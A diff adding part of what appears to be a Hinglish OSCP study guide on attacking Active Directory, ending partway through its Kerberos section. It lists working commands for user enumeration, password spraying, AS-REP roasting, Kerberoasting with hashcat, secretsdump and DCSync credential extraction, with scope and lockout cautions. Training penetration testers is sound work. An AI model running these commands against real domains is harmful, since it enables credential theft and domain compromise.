@@ -1,0 +1,1189 @@
+<h2 id="ref-9-active-directory-full-attack-chain">9. ACTIVE DIRECTORY --- POORI ATTACK CHAIN</h2>
+<blockquote>
+<p>⚠️ <strong>Exam note:</strong> Nov 2024 se AD set "assumed compromise" hai
+--- Day 1 par aapko low-priv domain username + password diya jaata hai, goal
+hai poora DC compromise. Isliye AD SET khud neeche diye <strong>PHASE 2</strong>
+se shuru hota hai. PHASE 1 (unauthenticated) abhi bhi ek asli skill hai --- yeh
+un standalone machines par dikhta hai jo AD se judi services ko chhooti hain, aur asli
+engagements mein bhi --- bas yeh ummeed mat rakho ki AD set ke ANDAR
+ghusne ka tareeka yahi hoga.</p>
+</blockquote>
+<details id="ref-9-0a-issued-domain-credential-first-ten-minutes">
+<summary>🚦 9.0A Diya Gaya Domain Credential — Pehle 10 Minute + Failure Rescue</summary>
+<p><code>[DECISION:AD]</code> <code>[REQ:DOMAIN_CREDS]</code> <code>[AD:AUTH-RESCUE]</code></p>
+<blockquote>
+<p><strong>Goal:</strong> diye gaye account ko verified domain visibility aur ek evidence-backed path mein badlo. Yeh ek sequence hai, spray nahi. Ise sirf jaani-pehchaani, in-scope services par chalao aur jaise hi koi mazboot signal dikhe, ruk jaao.</p>
+</blockquote>
+<h3>1. Credential ko dosh dene se pehle ground truth pakki karo</h3>
+<pre class="ref-code"><code class="language-bash"># Ye values pehle issued credential/DNS se DERIVE karo — neeche ki har value ek
+# EXAMPLE hai. Domain/DC issued account se aate hain (user@domain / woh DC jiske
+# against account issue hua tha); un par bharosa karne se pehle DNS se confirm karo:
+#   dig _ldap._tcp.dc._msdcs.<domain-from-issued-account> SRV +short
+#   getent hosts <dc-hostname-from-the-issued-context>
+export DOMAIN='domain.local'
+export DC='dc01.domain.local'
+export DC_IP='10.10.10.10'
+export BASE_DN='DC=domain,DC=local'
+export AUTH_USER='issued.user'
+export AUTH_PASS='issued-password'
+
+getent hosts "$DC"
+dig @"$DC_IP" _ldap._tcp.dc._msdcs."$DOMAIN" SRV +short
+chronyc tracking 2&gt;/dev/null || systemctl is-active chrony 2&gt;/dev/null || sudo chronyd -q 'server $DC_IP iburst' 2&gt;/dev/null || sudo ntpsec-ntpdate -q "$DC_IP" 2&gt;/dev/null || echo "NEITHER sync tool is installed — install/use ntpdate manually; do NOT proceed until the clock matches the DC (date -u only PRINTS the time, it does not sync it)"
+mkdir -p loot/ad
+nmap -Pn -n -p 53,88,135,139,389,445,464,593,636,3268,3269,3389,5985,5986 "$DC_IP" -oA loot/ad/ad-baseline</code></pre>
+<p>Agar Kerberos skew bataye, to sahi DC/UTC offset verify karo, phir Kali ko sync karo aur <em>wahi</em> command dobara chalao. Transport/DNS/time failure password ke sahi ya galat hone ke baare mein kuch nahi kehta.</p>
+<h3>2. Pehle authentication saabit karo, phir rights enumerate karo</h3>
+<pre class="ref-code"><code class="language-bash">nxc smb "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN"
+nxc ldap "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN"
+smbclient -L "//$DC_IP/" -U "$DOMAIN/$AUTH_USER"
+
+nxc smb "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" --shares
+nxc ldap "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" --users
+nxc ldap "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" --groups</code></pre>
+<p><strong>Identity format:</strong> domain identity ke liye <code>-d DOMAIN</code>, <code>DOMAIN/user</code>, ya <code>user@domain.local</code> use karo. Saabit hue local account ke liye domain chhod do aur NetExec ka <code>--local-auth</code> use karo. Successful authentication ko kabhi share access, WinRM logon rights ya administrative execution ka saboot mat samjho.</p>
+<h3>3. High-signal domain data maango</h3>
+<pre class="ref-code"><code class="language-bash">impacket-GetUserSPNs "$DOMAIN/$AUTH_USER" -dc-ip "$DC_IP" -request -outputfile kerberoast.txt  # password prompt; password mein @/: ho to safe hai (prompt use sambhal leta hai)
+# Confirmed usernames save karne ke baad (9.2A dekho — validated list loot/valid-users.txt hai):
+impacket-GetNPUsers "$DOMAIN/" -dc-ip "$DC_IP" -request -no-pass -usersfile loot/valid-users.txt -outputfile asrep.txt
+
+bloodhound-ce-python -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -dc "$DC" -ns "$DC_IP" -c All --zip
+certipy find -u "$AUTH_USER@$DOMAIN" -p "$AUTH_PASS" -dc-ip "$DC_IP" -enabled -vulnerable -stdout | tee loot/ad/certipy-find.txt</code></pre>
+<p>Current principal ka outgoing control, group membership, sessions/admin rights, delegation, LAPS/gMSA visibility aur certificate paths dekho. Har nayi identity ya bade directory change ke baad dobara collect karo.</p>
+<h3>4. Tool badalne se pehle failure ko decode karo</h3>
+<table>
+<thead><tr><th>Signal</th><th>Yeh kya saabit karta hai</th><th>Agli faisla-kun jaanch</th></tr></thead>
+<tbody>
+<tr><td><code>KDC_ERR_PREAUTH_REQUIRED</code></td><td>Expected request flow; aksar isse confirm hota hai ki principal exist karta hai</td><td>Authenticated request jaari rakho; sirf isse AS-REP roastability saabit nahi hoti</td></tr>
+<tr><td><code>KRB_AP_ERR_SKEW</code></td><td>Time failure hai, password failure nahi</td><td>DC/time confirm karo, sync karo, bina badle dobara try karo</td></tr>
+<tr><td><code>KDC_ERR_S_PRINCIPAL_UNKNOWN</code></td><td>Hostname/SPN/service identity ki problem</td><td>FQDN use karo; DNS aur asli target verify karo</td></tr>
+<tr><td><code>KRB_AP_ERR_MODIFIED</code></td><td>Service ticket ko decrypt nahi kar pa rahi</td><td>FQDN/SPN/DNS, purane tickets aur duplicate identity check karo</td></tr>
+<tr><td><code>STATUS_LOGON_FAILURE</code> / <code>KDC_ERR_PREAUTH_FAILED</code></td><td>Di gayi identity/secret reject ho gayi</td><td>Unicode, local/domain form aur provenance ek baar check karo; baar-baar retry band karo</td></tr>
+<tr><td><code>STATUS_ACCESS_DENIED</code> / WinRM authorization error</td><td>Resource/logon/action authorized nahi hai; credential phir bhi valid ho sakta hai</td><td>SMB/LDAP/native client se validate karo aur exact rights dekho</td></tr>
+<tr><td><code>STATUS_BAD_NETWORK_NAME</code></td><td>Maanga gaya share galat hai</td><td>Shares list karo, phir bilkul wahi naam use karo jo return hua</td></tr>
+<tr><td>NetExec <code>[+]</code> bina <code>Pwn3d!</code></td><td>Authentication accept ho gaya; admin execution saabit nahi hua</td><td>Permitted data/rights enumerate karo</td></tr>
+<tr><td><code>Pwn3d!</code></td><td>Protocol-specific administrative/code-execution capability ka ishara mila</td><td>Matching client use karo; naye token ko isse verify karo: <code>whoami /all</code></td></tr>
+<tr><td>Unknown option/import/usage error</td><td>Local tool/version ki problem</td><td>Installed help/version padho; attack hypothesis ko phenk mat do</td></tr>
+</tbody>
+</table>
+<h3>5. Edge execution gate</h3>
+<ol>
+<li>Exact controlled source principal, target object aur edge/right ka naam likho.</li>
+<li>Zaroori host, protocol, session aur token context ka naam likho.</li>
+<li>Write se pehle read/query se prerequisite saabit karo.</li>
+<li>Kisi bhi mutation ke liye: current state, backup, minimal change, validation aur rollback record karo.</li>
+<li>Milne wali identity/access verify karo, dobara enumerate karo, aur graph dobara collect karo.</li>
+</ol>
+<p><strong>New-session rule:</strong> naya shell, remote protocol ya logon method alag token, groups, profile, network reachability aur credential visibility de sakta hai. Barabari maan lene ke bajaye dobara baseline banao.</p>
+</details>
+<details id="ref-9-0a-1-secretsdump-credential-extraction-gate">
+<summary>🧾 9.0A.1 secretsdump / Credential Extraction — Decision Gate</summary>
+<p><code>[AD:SECRETS] [CREDS:FANOUT] [OUTPUT:TRIAGE]</code></p>
+<blockquote><p><strong>Sirf credential hone par credential dumping mat chalao.</strong> Pehle woh right saabit karo jo extraction ko mumkin banata hai. Haal ke pass reports mein <code>secretsdump</code> ko AD mein high-value bataya gaya hai; kaam ka sabak prerequisite gate hai, andha dumping nahi.</p></blockquote>
+<pre class="ref-code"><code class="language-text">ASAL MEIN MERE PAAS KAUNSA RIGHT HAI?
+
+Member host par Local Administrator / uske barabar ka right hai?
+  → remote SAM/LSA extraction justified ho sakta hai
+  → sirf wahi collect karo jo path ko aage badhaye
+
+Domain par replication rights hain (DCSync)?
+  → pehle ek zaroori domain account nikalo
+
+Dono mein se koi prove nahi hua?
+  → andaze se secretsdump par mat jao
+  → admin rights / ACLs / sessions / groups / delegation / services enumerate karo
+</code></pre>
+<h3>Member-host admin path</h3>
+<pre class="ref-code"><code class="language-bash"># $TARGET = woh member host jahan tumne admin prove kiya (uska IP ya FQDN — yahin
+# define karo; ye is file mein kahin aur define NAHI hai):
+export TARGET='<member-host-ip-or-fqdn>'
+# Pehle admin capability alag se prove karo.
+impacket-secretsdump "$DOMAIN/$AUTH_USER@$TARGET"
+impacket-secretsdump -hashes ":$NTLM" "$DOMAIN/$AUTH_USER@$TARGET"
+</code></pre>
+<h3>DCSync / replication-rights path</h3>
+<pre class="ref-code"><code class="language-bash"># Sirf replication rights prove hone ke baad; us account se shuru karo jo chahiye.
+DCSYNC_USER='Administrator'
+impacket-secretsdump -just-dc-user "$DCSYNC_USER" -dc-ip "$DC_IP" "$DOMAIN/$AUTH_USER@$DC"
+</code></pre>
+<pre class="ref-code"><code class="language-text">mila hua material
+  → source + principal + scope record karo
+  → relevant in-scope services test karo
+  → auth aur admin ya execution alag alag prove karo
+  → nayi identity/session mili? phir enumerate karo + BloodHound phir collect karo
+</code></pre>
+<p><strong>Failure decoder:</strong> access denied = rights; RPC/SMB failure = path/protocol; usage/import error = local tool/version. Teeno ko "bad credentials" mat kaho.</p>
+</details>
+<details id="ref-9-0b-ad-ten-case-sanity-map">
+<summary>🧭 9.0B AD Ten-Case Sanity Map — OSCP-Safe</summary>
+<p><strong>Yeh pehchaan ka map hai, upar-se-neeche chalane wali checklist nahi.</strong> Current evidence, exact prerequisites aur current OffSec rules agla action chunte hain.</p>
+<pre class="ref-code"><code class="language-text">AMLI CHAIN
+context → identity → roast/visibility → graph → exact edge → kaam ka access
+→ local privesc / credential ki talash → phir collect karo → domain objective → saboot</code></pre>
+<table><thead><tr><th>#</th><th>Technique</th><th>OSCP stance</th><th>Faisla-kun prerequisite / agli soch</th></tr></thead><tbody>
+<tr><td>1</td><td>LLMNR / NBT-NS poisoning</td><td><strong>BLOCKED ACTION</strong></td><td>Poison/spoof mat karo. Sirf Responder analyze mode ya passive capture.</td></tr>
+<tr><td>2</td><td>Password spraying</td><td><strong>GUARDED</strong></td><td>Pehle lockout policy — use isse padho: <code>nxc smb "$DC_IP" -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" --pass-pol</code> (ya LDAP password-policy query) aur lockout threshold se neeche raho; bahut chhota evidence-derived set rakho; pehle one-host reuse ko tarjeeh do.</td></tr>
+<tr><td>3</td><td>Kerberoasting</td><td><strong>CORE</strong></td><td>SPN/service-account evidence → TGS maango → justified ho to offline crack karo.</td></tr>
+<tr><td>4</td><td>AS-REP roasting</td><td><strong>CORE</strong></td><td>Confirmed user jiska pre-auth disabled hai; sirf PREAUTH_REQUIRED roastability nahi hai.</td></tr>
+<tr><td>5</td><td>NTLM relay / coercion</td><td><strong>RULE-SENSITIVE</strong></td><td>Yeh default exam path nahi hai. Ise prohibited spoofing/poisoning ke saath kabhi mat jodo; kisi bhi relay/coercion action se pehle current OffSec exam guide (rules section) dobara check karo — yahan koi relay *command* nahi di gayi hai; ESC8 (9.7) / Certighost (9.7B) triage cards hain, relay instructions nahi. Gate: NTLM-relay feasibility — signing disabled + ek relayable endpoint (case 3).</td></tr>
+<tr><td>6</td><td>Pass-the-Hash</td><td><strong>CORE</strong></td><td>Valid NTLM material + protocol support; authorization alag se saabit karo.</td></tr>
+<tr><td>7</td><td>ACL / ACE abuse</td><td><strong>CORE</strong></td><td>Exact edge saabit karo; read/backup → minimum reversible change → verify → rollback.</td></tr>
+<tr><td>8</td><td>DCSync</td><td><strong>CONDITIONAL</strong></td><td>Replication rights saabit hon; pehle sirf ek zaroori account collect karo.</td></tr>
+<tr><td>9</td><td>AD CS abuse</td><td><strong>CORE / CONDITIONAL</strong></td><td>Exact ESC path ke liye CA + template + enrollment/control prerequisites.</td></tr>
+<tr><td>10</td><td>Golden Ticket</td><td><strong>LATE / OPTIONAL</strong></td><td>KRBTGT material + domain SID; objective mil jaane ke baad aam taur par zaroori nahi.</td></tr>
+</tbody></table>
+<p><strong>Mental shortcut:</strong> "Top 10" wale khayal ko sirf coverage reminder ki tarah use karo. Exam ka fast path hai: diya gaya credential → DNS/time → SMB/LDAP → Kerberos visibility → BloodHound outgoing control → AD CS/exact edge → lateral access → local enumeration → dobara collect → evidence.</p>
+</details>
+
+<details id="ref-9-1-ad-attack-flow-overview">
+<summary>🗺️ 9.1 AD Attack Flow Overview</summary>
+<p><code>[AD:FLOW]</code></p>
+<h3>2026 Exam Fast Path — Diye Gaye Domain Credentials</h3>
+<pre class="ref-code"><code class="language-text">ISSUED USER AUR PASSWORD
+        ↓
+domain + DC + DNS pehchaano
+        ↓
+NXC: SMB / LDAP / WinRM / RDP rights
+        ↓
+shares + SYSVOL + scripts + user ke descriptions
+        ↓
+Kerberoast / AS-REP ke mauke
+        ↓
+BloodHound collection
+        ↓
+BAHAR JAATA CONTROL / ACL / GROUP / DELEGATION / LAPS / gMSA / AD CS
+        ↓
+pehla shell lo
+        ↓
+LOCAL WINDOWS PRIVESC + CREDENTIAL KI TALASH
+        ↓
+set up pivot if needed
+        ↓
+HAR NAYI IDENTITY KE SAATH ENUMERATION DOBARA KARO
+</code></pre>
+<p>Quick commands — SMB/LDAP lines pehle se 9.0A §2 mein hain; yahan dobara nahi di gayi. SYSVOL/scripts/descriptions: <code>smbclient //$DC_IP/SYSVOL -U $DOMAIN/$AUTH_USER -c 'recurse; ls'</code> aur <code>bloodyAD -H $DC -i $DC_IP -d $DOMAIN -u $AUTH_USER -p $AUTH_PASS get object &lt;user&gt; --attr description</code>. Sirf WinRM validation naya hai:</p>
+<pre class="ref-code"><code class="language-bash"># $TARGET = ek justified WinRM host (IP ya FQDN — woh host jahan tum asal mein
+# log on karoge, default mein DC nahi):
+export TARGET='<winrm-host-ip-or-fqdn>'
+# Pehle ek justified WinRM host validate karo; sirf observed reachability / Credential Debt se expand karo.
+nxc winrm "$TARGET" -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN"
+</code></pre>
+<p><strong>BloodHound rule:</strong> sirf "shortest path to Domain Admin" mat dekho. Current user ka <strong>outgoing object control</strong>, group membership, writable objects, delegation relationships, session/admin relationships aur certificate se jude paths dekho. Jab bhi nayi identity mile, graph dobara chalao/dobara samjho.</p>
+<p><strong>Pivot rule:</strong> OffSec confirm karta hai ki AD set mein pivoting ki zaroorat pad sakti hai. Har foothold ke baad routes aur reachable services dobara enumerate karo.</p>
+<pre class="ref-code"><code>PHASE 1: BINA AUTH KE (sirf jab woh surface maujood ho)
+  ├── Enumerate karo: nmap, nxc, rpcclient, ldapsearch, enum4linux-ng
+  ├── EXAM: LLMNR/NBT-NS poisoning ya spoofing use mat karo
+  ├── AS-REP request sirf confirmed usernames ke liye
+  └── Blind spray nahi: policy dekho aur sirf evidence se mile candidates use karo
+
+PHASE 2: AUTH KE SAATH (diya gaya / mila hua low-priv user)
+  ├── Tools badalne se pehle DNS, time, SMB aur LDAP prove karo
+  ├── Shares, SYSVOL, scripts, descriptions, users, groups, computers dekho
+  ├── Kerberoast / AS-REP material → save karo → pehchaano → justified ho to crack karo
+  ├── BloodHound: current principal ka outgoing control aur sabse chhote owned paths
+  ├── ACL, delegation, LAPS, gMSA aur AD CS ke prerequisites
+  └── Ek exact edge ko prove/act/verify/restore desk se aage badhao
+
+PHASE 3: LATERAL MOVEMENT — side mein badhna
+  ├── Har naye credential ko sirf munasib exposed in-scope services par test karo
+  ├── Password/hash/ticket/certificate ko supported protocol se milao
+  ├── Protocol/session record karo, kyunki token context badal jata hai
+  └── Har nayi identity ya route ke baad dobara enumerate aur dobara collect karo
+
+PHASE 4: DOMAIN KA OBJECTIVE
+  ├── Exact final edge aur zaroori service validate karo
+  ├── Targeted collection ko pehle rakho (misaal ke taur par pehle ek DCSync user)
+  ├── Proof/report evidence milte hi turant capture karo
+  └── Temporary badlav wapas karo; persistence nahi, jab tak objective na maange — agar karo, to hatana record karo
+</code></pre>
+</details>
+<details id="ref-9-2-unauthenticated-enumeration">
+<summary>🔍 9.2 Unauthenticated Enumeration</summary>
+<pre class="ref-code"><code class="language-bash"># Is section ke variables: $DC_IP aur $DOMAIN 9.0A se aate hain — agar tum seedha
+# 9.2 par aa gaye ho, to pehle 9.0A export block chalao. Neeche $IP DC ka alias hai,
+# yahin define kiya gaya hai taaki ye section standalone chale:
+export IP="$DC_IP"
+mkdir -p loot/ad
+# ── SHURUAATI RECON ──
+# nxc fingerprint (bina creds ke bhi):
+nxc smb $IP              # Dikhaata hai: OS, hostname, domain, signing
+nxc smb $IP --shares -u '' -p ''   # Null session ke shares
+nxc smb $IP --shares -u 'guest' -p ''
+
+# Enum4linux-ng (null session) — is file mein ek hi tool naam (9.1 ne
+# enum4linux-ng kaha tha; yahan purana `enum4linux -a` hi mismatch tha):
+enum4linux-ng -a $IP 2&gt;/dev/null | tee loot/ad/enum4linux.txt
+
+# ── KERBRUTE USER ENUM ──
+# Evidence se mile users/names se shuru karo; enumeration bounded rakho.
+# Pehle user list BANAO — 9.2A dekho (offline candidate generation). Is file ki
+# validated list loot/valid-users.txt hai (har jagah ek hi filename).
+kerbrute userenum -d $DOMAIN username_candidates.txt --dc $IP -o loot/valid-users.txt
+# Badi generic username lists par mat kudo, jab tak koi khaas clue use justify na kare.
+
+# Naam pages/docs/email mein mile lekin username format pata nahi? Pehle candidates banao.
+# Pasandeeda: built-in AD username generator (offline, dedupe, convention inference).
+# Phir unhe Kerbrute/RPC/LDAP se validate karo. Seedha password spraying par mat kudo.
+# Example input: Firstname,Lastname (CSV/TAB/space-delimited formats supported hain).
+# names.txt abhi exist nahi karta — use un naamon se banao jo tumhe asal mein mile:
+#   printf 'Firstname,Lastname\n' > names.txt   # har line par ek asal naam
+# username-anarchy default mein cwd mein NAHI hota — pehle use install/clone karo
+# (9.2A dekho), ya upar wala built-in AD username generator use karo.
+./username-anarchy --input-file names.txt > username_candidates.txt
+# Jab ek asal format pata chal jaye, sirf wahi format chun kar noise kam karo, e.g.:
+./username-anarchy --input-file names.txt --select-format first.last > username_candidates.txt
+
+# ── RPC USER ENUM (null session) ──
+rpcclient -U "" -N $IP -c "enumdomusers"
+rpcclient -U "" -N $IP -c "querydominfo"
+# RID enumeration — EK method use karo. nxc --rid-brute preferred hai (ek invocation):
+nxc smb $IP -u '' -p '' --rid-brute | tee loot/ad/rid_cycle.txt
+# Sirf tab jab nxc --rid-brute available na ho, neeche wala rpcclient loop use karo, pehle
+# 100 RIDs tak bounded (purana loop ~1,000 sequential RPC calls chalata tha aur phir
+# wahi kaam nxc se duplicate karta tha):
+# for i in $(seq 1 100); do
+#   rpcclient -U "" -N $IP -c "queryuser $(printf '0x%x' $i)" 2&gt;/dev/null | grep "User Name"
+# done
+
+# ── LDAP ANONYMOUS (bina auth) ──
+ldapsearch -x -H ldap://$IP -b "dc=$(echo $DOMAIN | tr '.' ','|sed 's/,/,dc=/g')" 2&gt;/dev/null | tee loot/ad/ldap_anon.txt
+# Zyada structured:
+ldapdomaindump $IP -o loot/ad/ldapdump 2&gt;/dev/null   # Koi auth attempt nahi
+</code></pre>
+</details>
+
+<details id="ref-9-2a-ad-username-candidate-generation">
+<summary>👤 9.2A AD Username Candidate Generation — Pehle Offline</summary>
+<p><code>[AD:USERNAMES] [AD:KERBEROS]</code></p>
+<p><strong>Purpose:</strong> scope mein pehle se mile asli naamon ko ek <em>chhoti hypothesis list</em> mein badlo. Generation offline hai. Generated string tab tak valid account nahi hai jab tak Kerberos/LDAP/RPC use saabit na kare.</p>
+<pre class="ref-code"><code class="language-bash"># Exam ke dauraan preferred: Windows / AD → AD username candidate generator.
+# Ye naamon ko normalize karta hai, candidates dedupe karta hai, ek observed account se naming convention
+# infer kar sakta hai, aur username_candidates.txt export kar sakta hai (use neeche wali kerbrute line se loot/valid-users.txt mein validate karo).
+
+# Jab pehle se installed ho to external fallback:
+./username-anarchy --input-file names.txt > username_candidates.txt
+# Jab ek asal convention pata chal jaye, sirf wahi convention generate karo:
+./username-anarchy --input-file names.txt --select-format first.last > username_candidates.txt
+
+# Sirf USERNAMES validate karo — ye password spray nahi hai:
+kerbrute userenum -d "$DOMAIN" username_candidates.txt --dc "$DC_IP" -o loot/valid-users.txt
+
+# Jab Kerbrute munasib na ho to alternatives:
+rpcclient -U "" -N "$DC_IP" -c "enumdomusers"
+ldapsearch -x -H "ldap://$DC_IP" -b "$BASE_DN" '(objectClass=user)' sAMAccountName</code></pre>
+<div class="ref-note"><b>Pattern order:</b> evidence-backed conventions se shuru karo, jaise <code>first.last</code>, <code>flast</code>, <code>firstl</code>, <code>firstlast</code>, ya <code>first</code>. Agar ek jaana-pehchaana employee ek pattern par fit hota hai, to unrelated formats banana band karo aur baaki naamon ke liye wahi convention use karo.</div>
+<div class="ref-warn"><b>20-character option:</b> app classic <code>sAMAccountName</code> hypothesis ke liye candidates ko clamp kar sakta hai. Jab evidence kisi alag identifier/UPN convention ki taraf ishara kare, to yeh option band kar do. Yeh mat maano ki generated candidate exist karta hai, aur username enumeration ko uncontrolled password testing mein mat badlo.</div>
+</details>
+
+<details id="ref-9-2b-credspray-targeted-credential-validation">
+<summary>🔑 9.2B CredSpray — Targeted Credential Validation (NetExec)</summary>
+<p><code>[AD:CREDS] [AD:SPRAY] [GUARDED]</code></p>
+<p><strong>Purpose:</strong> CredSpray NetExec (<code>nxc</code>) ke aas-paas ka ek Bash wrapper hai, chune gaye protocols par jaane-pehchaane, evidence-derived credentials ko validate karne ke liye. Yeh alag user/password/hash files ya ek combined credential file sambhal sakta hai. Ise sirf explicitly in-scope systems par aur domain password/lockout policy check karne ke baad hi use karo.</p>
+<div class="ref-warn"><strong>Exam / lockout guard:</strong> broad spray ya badi password list mat chalao. Ek baar mein ek evidence-backed candidate ko tarjeeh do, attempts ko jaane hue lockout threshold ke andar rakho, aur confirmed credential milte hi ruk jaao. CredSpray ka default spray mode hai (har user har diye gaye password ke khilaf); yeh policy samajhne ka safe badal nahi hai.</div>
+<h3>Install (Kali)</h3>
+<pre class="ref-code"><code class="language-bash"># NetExec hi required backend hai
+command -v nxc &amp;&amp; nxc --version || pipx install netexec  # jab nxc pehle se exist kare to skip karo
+
+# CredSpray install karo
+pipx install credspray
+
+# Verify karo — NAAM install method par depend karta hai:
+#   pipx install credspray console script `credspray` install karta hai
+#   manual/GitHub clone install `credspray.sh` deta hai
+# Jo bhi tumhare install ne banaya use verify karo (successful install ke baad failing verify ka
+# matlab aam taur par ye hota hai ki tum doosra naam bula rahe ho):
+command -v credspray credspray.sh
+nxc --version
+credspray --help || credspray.sh --help</code></pre>
+<p>Agar installation ke baad command PATH par nahi hai, to naya shell kholo aur check karo: <code>pipx ensurepath</code>. CredSpray ke upstream documentation mein <code>pip3 install credspray</code> aur manual installation options bhi listed hain.</p>
+<h3>Aam usage</h3>
+<pre class="ref-code"><code class="language-bash"># Ek evidence se mila password, validated user list ke khilaf.
+# Prompt aane par sirf wahi protocol(s) chuno jo scope mein / reachable hain.
+# &lt;evidence-derived-password&gt; ek placeholder hai — use us EK password se badlo jo
+# evidence ne asal mein diya; banaya hua password kabhi paste mat karo.
+credspray.sh -t "$DC_IP" -u loot/valid-users.txt -p '<evidence-derived-password>' -a domain --spray
+
+# Plaintext passwords ki jagah NTLM hashes validate karo:
+credspray.sh -t "$DC_IP" -u loot/valid-users.txt -H loot/ntlm-hashes.txt -a domain --spray
+
+# Combined file: user:password / user:hash entries aur supported orphan entries.
+# -u aur -c ALAG files honi chahiye (ek user list vs ek combined credential file):
+credspray.sh -t "$DC_IP" -u loot/valid-users.txt -c loot/credentials.txt -a domain --no-spray
+
+# Agar kisi khaas host par proven local account test kar rahe ho, to local auth use karo:
+# Yahan $TARGET = wahi ek khaas host (IP/FQDN); -p EK password value leta hai,
+# file path nahi — path dene se literal string
+# 'loot/local-passwords.txt' se authenticate hoga. Eklauta password use karo:
+credspray.sh -t "$TARGET" -u loot/local-users.txt -p '<evidence-derived-local-password>' -a local --spray</code></pre>
+<h3>Yaad rakhne wale options</h3>
+<ul>
+<li><code>-t</code> target IP/hostname; <code>-u</code> username ya username file.</li>
+<li><code>-p</code> sirf ek password value (kabhi file path nahi); <code>-H</code> ek NTLM hash; <code>-c</code> combined credential file.</li>
+<li><code>-a domain</code> domain authentication ke liye; <code>-a local</code> local accounts ke liye; default dono hain.</li>
+<li><code>--spray</code> diye gaye users ko diye gaye credentials ke khilaf test karta hai (default); <code>--no-spray</code> har combination test karne ke bajaye corresponding credentials ko jodta hai.</li>
+<li>Protocol selection interactive hai; sirf wahi protocols chuno jo service discovery aur scope se justified hon.</li>
+</ul>
+<p><strong>Workflow:</strong> users enumerate karo → password policy/lockout threshold check karo → evidence se bahut chhota candidate set banao → ek candidate validate karo → successful identity aur protocol record karo → usi identity se dobara enumerate karo. Successful login se admin rights ka andaza mat lagao; permissions alag se verify karo.</p>
+<p><strong>References:</strong> Sirf pre-exam — use se pehle tool ko current OffSec rules ke khilaf verify karo; repo unpinned hai. <a data-pre-exam-only href="https://github.com/strikoder/CredSpray">CredSpray GitHub ↗</a> · <a data-pre-exam-only href="https://pypi.org/project/credspray/">PyPI documentation ↗</a> · <a data-pre-exam-only href="https://www.netexec.wiki/">NetExec documentation ↗</a>.</p>
+</details>
+<details id="ref-9-3-responder-analyze-mode-only">
+<summary>🛡️ 9.3 Responder — Sirf Analyze Mode</summary>
+<blockquote><p><strong>RULE-SENSITIVE:</strong> Responder sirf usi action ke liye use ho sakta hai jiski current exam guide ijazat de. Poisoning aur spoofing prohibited hain.</p></blockquote>
+<pre class="ref-code"><code class="language-bash"># Sirf passive analysis: requests ko jawab diye bina dekho.
+# Interface derive karo — tun0 sirf tab sahi hai jab wahi attack interface HO
+# (privesc file $LHOST ke baare mein bhi yahi chetaavni deti hai):
+IFACE=$(ip route 2&gt;/dev/null | awk '/default/ {print $5; exit}')
+echo "interface: $IFACE"
+sudo responder -I "$IFACE" -A
+
+# Jab sirf visibility chahiye to packet-level validation preferred hai.
+# Port 53 filter se hataya gaya: ye SAARA DNS traffic capture karta hai aur un
+# LLMNR/NBT-NS requests ko daba deta hai jinke baare mein ye section hai. Ise bound karo, aur file mein likho:
+mkdir -p loot/ad
+sudo tcpdump -ni "$IFACE" -c 50 -w loot/ad/llmnr.pcap 'udp port 5355 or udp port 137'
+</code></pre>
+<p>LLMNR/NBT-NS poisoning, WPAD responses, forced authentication, ya relay workflows enable mat karo. Agar zaroori action saaf nahi hai, to ruko aur official guide dobara check karo.</p>
+</details>
+<details id="ref-9-4-kerberos-attacks">
+<summary>🎫 9.4 Kerberos Attacks</summary>
+<p><code>[AD:KERBEROS]</code></p>
+<pre class="ref-code"><code class="language-bash"># Neeche $IP = DC (9.0A se $DC_IP) — is section ka Kerberos target:
+export IP="$DC_IP"
+# ── AS-REP ROASTING ──
+# Jin users par "Do not require Kerberos preauthentication" hai = vuln
+# Creds nahi chahiye!
+# 9.0A §3 jaisa hi form, standardised user file ke saath (loot/valid-users.txt —
+# 9.2 ne valid_users.txt likha tha, 9.2A ne loot/valid-users.txt; ab ek hi naam):
+impacket-GetNPUsers "$DOMAIN/" -dc-ip "$DC_IP" -request -no-pass -usersfile loot/valid-users.txt -outputfile asrep_hashes.txt
+# Windows se:
+Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt
+# Crack karo (hashcat -m 18200):
+# Stock Kali rockyou GZIPPED deta hai — pehle use gunzip karo warna hashcat ko koi file nahi milegi:
+gunzip -k /usr/share/wordlists/rockyou.txt.gz 2&gt;/dev/null || echo "rockyou already extracted"
+grep -c 'krb5asrep' asrep_hashes.txt; head -n 2 asrep_hashes.txt  # cracking se pehle format verify karo
+hashcat -m 18200 asrep_hashes.txt /usr/share/wordlists/rockyou.txt
+
+# ── KERBEROASTING ──
+# Valid credentials ke saath:
+impacket-GetUserSPNs $DOMAIN/$AUTH_USER -dc-ip $DC_IP -request
+impacket-GetUserSPNs $DOMAIN/$AUTH_USER -dc-ip $DC_IP -request -outputfile kerb_hashes.txt
+impacket-GetUserSPNs $DOMAIN/$AUTH_USER -dc-ip $DC_IP -request -no-pass -k  # ccache ke saath
+# Windows se:
+Rubeus.exe kerberoast /format:hashcat /outfile:kerb_hashes.txt
+Rubeus.exe kerberoast /user:targetuser /format:hashcat
+# Invoke-Kerberoast (PowerView):
+Invoke-Kerberoast -OutputFormat Hashcat | fl
+# Crack karo (hashcat -m 13100):
+grep -c 'krb5tgs' kerb_hashes.txt; head -n 2 kerb_hashes.txt  # cracking se pehle format verify karo
+hashcat -m 13100 kerb_hashes.txt /usr/share/wordlists/rockyou.txt
+hashcat -m 13100 kerb_hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule
+
+# ── TARGETED KERBEROAST (agar GenericWrite hai) ──
+# Target user account par SPN set karo, phir use kerberoast karo:
+# Precondition: Set-ADUser ko Windows host par ActiveDirectory module (RSAT) chahiye,
+# us host ke saath jise us user ka SPN likhne ka right hai — aise host se chalao,
+# pehle Import-Module ActiveDirectory ke saath. `http/fake` valid SPN nahi hai: target ka
+# asal FQDN use karo.
+Import-Module ActiveDirectory
